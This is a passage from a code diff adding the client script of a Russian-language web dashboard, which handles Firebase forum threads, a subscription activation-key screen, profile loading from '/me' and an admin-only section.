+        div.innerHTML = '<div style="color:#003d8c;font-weight:bold;font-size:12px;margin-bottom:2px;">' + escapeHtml(d.title||'') + '</div><div style="color:#666;font-size:10px;">Автор: ' + escapeHtml(d.author||'') + '</div>';
+        wrap.appendChild(div);
+      });
+    });
+  } catch(e) {}
+}
+window.viewThread = function(id){
+  var t = infoThreadsCache.find(function(x){ return x.id === id; });
+  if (!t) return;
+  alert('Тема: ' + t.title + '\n\n' + t.content);
+};
+window.createNewThread = function(){
+  if (!firebaseDb) { alert('Firebase не загружен'); return; }
+  var t = (($('newThreadTitle') || {}).value || '').trim();
+  var c = (($('newThreadContent') || {}).value || '').trim();
+  if (!t || !c) return;
+  var fs = window.__fs;
+  fs.addDoc(fs.collection(firebaseDb, 'forum_threads'), {
+    title:t, content:c, author:meUsername, category:'information', timestamp: fs.serverTimestamp()
+  }).then(function(){
+    closeNewThreadModal();
+    var ti = $('newThreadTitle'); if (ti) ti.value = '';
+    var ci = $('newThreadContent'); if (ci) ci.value = '';
+  }).catch(function(e){ alert('Ошибка: ' + e.message); });
+};
+window.openNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'flex'; };
+window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'none'; };
+
+(function init(){
+  fetch('/me').then(r=>r.json()).then(me => {
+    meUsername = me.username || 'local';
+    meRole = me.role || 'user';
+    setText('pUsername', meUsername);
+    setText('pRole', meRole);
+    setText('pSub', me.expires_at ? new Date(me.expires_at).toLocaleDateString() : 'Lifetime');
+    setText('headerUsername', meUsername);
+
+    if (me.no_subscription || me.banned) {
+      document.body.innerHTML = '';
+      var msg = me.banned ? 'Аккаунт заблокирован.' : 'Подписка истекла или отсутствует.';
+      var box = document.createElement('div');
+      box.style.cssText = 'position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;background:#d4d8dc;color:#222;font-family:Verdana,sans-serif;gap:16px;z-index:99999;';
+      box.innerHTML = '<div style="background:#f2f2f2;border:1px solid #a0a0a0;padding:24px;min-width:340px;text-align:center;box-shadow:3px 3px 12px rgba(0,0,0,0.4);">' +
+                      '<div style="color:#5a7a9a;font-size:14px;font-weight:bold;margin-bottom:12px;">ВНИМАНИЕ</div>' +
+                      '<div style="margin-bottom:12px;">' + msg + '</div>' +
+                      (me.banned ? '' : '<input id="__actkey" placeholder="KARA-XXXXXX" style="padding:6px;width:100%;margin-bottom:8px;border:1px solid #808080;font-family:Verdana,sans-serif;"><button id="__actbtn" class="btn" style="width:100%;padding:6px;">Активировать</button>') +
+                      '</div>';
+      document.body.appendChild(box);
+      var btn = document.getElementById('__actbtn');
+      if (btn) btn.onclick = function(){
+        var k = document.getElementById('__actkey').value.trim();
+        fetch('/activate', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({key:k})})
+          .then(r=>r.json()).then(d=>{ if(d.ok) location.reload(); else alert(d.error||'Ошибка'); });
+      };
+      return;
+    }
+
+    if (meRole === 'admin') {
+      var admSec = $('admin-section'); if (admSec) admSec.style.display = 'block';
+    }
+    connectWs();
+  }).catch(()=>{ connectWs(); });
+})();
+</script>
+</body>
+</html>
